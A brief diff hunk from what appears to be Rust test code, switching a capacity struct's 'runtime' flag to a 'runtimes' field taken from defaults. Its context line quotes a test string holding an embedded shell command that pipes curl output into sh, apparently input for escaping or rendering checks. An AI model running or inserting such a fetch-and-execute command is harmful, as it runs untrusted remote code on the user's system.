@@ -3656,7 +3656,7 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
         down.exposed_by = Some(vec!["control_plane".into(), "box".into(), "down".into()]);
         let g = 1u64 << 30;
         up.capacity = Some(crate::serve::capacity::Capacity {
-            runtime: true,
+            runtimes: crate::serve::capacity::Capacity::default().runtimes,
             cpus: Some(8),
             mem_total: Some(32 * g),
             mem_available: Some(14 * g),
